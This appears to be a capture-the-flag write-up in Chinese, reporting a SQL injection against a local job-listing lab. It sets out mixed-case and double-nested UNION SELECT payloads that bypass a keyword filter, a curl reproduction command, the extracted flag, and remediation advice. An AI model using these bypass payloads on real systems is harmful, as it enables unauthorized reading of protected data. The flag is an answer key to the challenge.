@@ -1,0 +1,202 @@
+# SQLi 靶场渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:8000/ |
+| 靶场名称 | Ultimate Job Aggregator |
+| 防护机制 | Allowlist 白名单过滤词静默剥离 |
+| 测试类型 | SQL 注入（联合查询） |
+| 测试结果 | 成功绕过白名单过滤，提取 flag |
+| Flag | `flag{582d82bb-2c1f-4ba5-9357-e8b94217957f}` |
+| 风险记录 ID | 683 |
+| 严重度 | HIGH |
+
+## 2. 目标环境识别
+
+### 2.1 服务端指纹
+
+- HTTP Server: uvicorn（Python 异步 ASGI 服务器）
+- 框架推断: FastAPI（基于 JSON body 输入、`{"detail": "..."}` 错误响应格式）
+- 数据库: SQLite（通过 sqlite_master 枚举确认）
+- 前端: Bootstrap 4.5.2
+
+### 2.2 应用结构
+
+页面为单一 Job Aggregator 表单，提供按 type 筛选功能：
+
+- 表单端点: `POST /jobs`
+- 请求格式: `Content-Type: application/json`
+- 请求体字段: `{"job_type": "<value>"}`
+- 合法值域: `back-end`、`front-end`、`private`、空字符串
+- 响应格式: JSON 数组，每项含 `id`、`name`、`type`、`description` 四个字段
+
+### 2.3 数据库结构
+
+通过 UNION 注入读取 sqlite_master，确认仅存在一张用户表：
+
+```sql
+CREATE TABLE jobs (
+    id INTEGER PRIMARY KEY,
+    name TEXT,
+    type TEXT,
+    description TEXT
+)
+```
+
+表内数据共 4 条记录：
+
+| id | name | type | description |
+|----|------|------|-------------|
+| 1 | Senior Frontend Dev | front-end | reactjs |
+| 2 | Staff Backend Python | back-end | django |
+| 3 | Hidden job | private | flag{582d82bb-2c1f-4ba5-9357-e8b94217957f} |
+| 4 | Frontend Dev | front-end | angular |
+
+## 3. 执行过程
+
+### 3.1 注入点发现（子任务 1-1）
+
+通过 GET 请求获取完整 HTML 源码，分析 JavaScript 逻辑，确认：
+
+- 无 GET 查询参数注入面
+- 唯一用户可控输入: POST /jobs 的 JSON body 字段 `job_type`
+- 前端代码将 `job_type` 值原样传入后端查询
+
+### 3.2 注入点确认与基线建立（子任务 1-2）
+
+| 请求 | Body | 响应状态码 | 响应内容 |
+|------|------|-----------|----------|
+| 基线 | `{"job_type":"back-end"}` | 200 | `[{"id":2,"name":"Staff Backend Python","type":"back-end","description":"django"}]` |
+| 触发 | `{"job_type":"back-end'"}` | 500 | Internal Server Error |
+
+结论：单引号导致后端 SQL 语法错误，确认 `job_type` 值直接拼接进查询语句，未使用参数化查询。
+
+### 3.3 Allowlist 拦截词边界探测（子任务 1-3）
+
+对以下 SQL 关键词逐一作为 `job_type` 值提交，记录响应差异：
+
+**被拦截词（静默剥离后返回全部记录）：**
+
+- SELECT
+- UNION
+- FROM
+- WHERE
+- OR
+- AND
+
+判定依据：这些词被从输入中移除后，`job_type` 变为空字符串，触发后端 "All" 分支返回全部 3 条公开记录。
+
+**未被拦截词（透传后返回空数组）：**
+
+- DROP、INSERT、UPDATE、DELETE、EXEC、SLEEP、BENCHMARK、LIKE、IN、BETWEEN、SUBSTR、SUBSTRING、GROUP、ORDER、BY、HAVING、LIMIT、OFFSET、JOIN、CREATE、ALTER
+
+**注释符：**
+
+- `--` 未被拦截，可用于闭合 SQL
+- `/*--*/` 导致 500（可能存在部分剥离冲突）
+
+**拦截形式：** 非 HTTP 403 拒绝，而是服务端对输入字符串执行精确匹配后静默移除（strip），无任何错误提示。
+
+### 3.4 绕过构造与验证（子任务 1-4）
+
+| 被拦截词 | 有效绕过形式 | 原理 | 失效形式 |
+|----------|-------------|------|----------|
+| SELECT | `sElEcT`（混合大小写） | 过滤仅匹配精确大小写，混合大小写不命中 | `SE/**/ECT`（触发 500） |
+| UNION | `unIoN`（混合大小写）、`UNIunionON`（双写嵌套） | 同上 / 内层小写被剥离后拼回大写 | `UNIOIONN`（剥离位置错误） |
+| FROM | `FrOm`（混合大小写）、`FRfromOM`（双写嵌套） | 同上 / 内层小写被剥离后拼回大写 | `/**/` 穿插触发 500 |
+| AND | `||` 替代（SQL 字符串连接运算符） | 非关键词等价替换 | 直接大写被剥离 |
+
+成功验证的 UNION SELECT payload：
+
+```
+back-end' unIoN sElEcT 1,2,3,4--
+```
+
+响应：`[{"id":1,"name":2,"type":3,"description":4},{"id":2,"name":"Staff Backend Python","type":"back-end","description":"django"}]`
+
+确认 4 列 UNION 通路可用。
+
+### 3.5 Flag 提取（子任务 1-5）
+
+**最终触发 Payload：**
+
+```json
+{"job_type":"back-end' unIoN sElEcT id,name,type,description FrOm jobs--"}
+```
+
+**完整响应：**
+
+```json
+[
+  {"id":1,"name":"Senior Frontend Dev","type":"front-end","description":"reactjs"},
+  {"id":2,"name":"Staff Backend Python","type":"back-end","description":"django"},
+  {"id":3,"name":"Hidden job","type":"private","description":"flag{582d82bb-2c1f-4ba5-9357-e8b94217957f}"},
+  {"id":4,"name":"Frontend Dev","type":"front-end","description":"angular"}
+]
+```
+
+**对照验证：**
+
+- 直接提交 `{"job_type":"private"}` → `{"detail":"Only admins can see private jobs"}`（权限控制正常）
+- UNION 注入绕过权限控制 → 成功读取 id=3 的 private 记录，description 字段包含 flag
+
+### 3.6 风险留档（子任务 1-6）
+
+通过 cybersecurity-risk 工具完成落档：
+
+| 字段 | 值 |
+|------|-----|
+| 记录 ID | 683 |
+| 目标 | http://127.0.0.1:8000/jobs |
+| 类型 | sqli |
+| 严重度 | high |
+| 参数 | job_type (JSON body field) |
+| Payload | `back-end' unIoN sElEcT id,name,type,description FrOm jobs--` |
+
+## 4. 复现步骤
+
+```bash
+curl -s -X POST http://127.0.0.1:8000/jobs \
+  -H "Content-Type: application/json" \
+  -d '{"job_type":"back-end'\'' unIoN sElEcT id,name,type,description FrOm jobs--"}'
+```
+
+预期输出包含：`flag{582d82bb-2c1f-4ba5-9357-e8b94217957f}`
+
+## 5. 防护缺陷分析
+
+### 5.1 根因
+
+后端将用户输入直接拼接进 SQL 查询语句，未使用参数化查询（Prepared Statement）或 ORM 安全接口。
+
+### 5.2 Allowlist 过滤机制缺陷
+
+| 缺陷 | 说明 |
+|------|------|
+| 精确匹配 | 仅对固定大小写形式执行字符串移除，未做 case-insensitive 处理 |
+| 可预测剥离 | 使用 `str.replace()` 单次遍历，双写嵌套可复活被剥离的关键词 |
+| 覆盖不全 | 仅拦截 6 个高频词，未覆盖 `--`（SQL 注释）、`||`（逻辑或替代）、`LIMIT`/`OFFSET` 等辅助词 |
+| 静默模式 | 不返回拦截提示，攻击者可精确探测过滤边界 |
+
+### 5.3 权限控制缺陷
+
+`private` 类型记录的权限检查仅在应用层 WHERE 条件中实现，未对 UNION 注入返回的额外行做二次过滤。攻击者通过 UNION 构造绕过 WHERE 限制读取受保护数据。
+
+## 6. 修复建议
+
+1. **参数化查询**：使用 SQLite prepared statement，将 `job_type` 作为绑定参数传入，彻底消除拼接风险。
+2. **移除字符串过滤**：不依赖关键词黑名单/白名单，改用类型约束（如正则验证输入格式为合法 job type 枚举值）。
+3. **权限检查下推**：对 `private` 记录的访问控制应在数据库层面实现（如行级安全策略），而非仅依赖查询 WHERE 子句。
+4. **错误处理**：生产环境应屏蔽 500 原始响应，返回统一错误信息，避免泄露内部实现细节。
+
+## 7. 结论
+
+本次渗透测试完整闭环达成全部交付目标：
+
+- 注入点识别与确认
+- Allowlist 拦截词集合还原（6 词：SELECT/UNION/FROM/WHERE/OR/AND）
+- 绕过技术验证（混合大小写 / 双写嵌套）
+- Flag 原文提取：`flag{582d82bb-2c1f-4ba5-9357-e8b94217957f}`
+- 风险记录落档：ID 683，严重度 HIGH
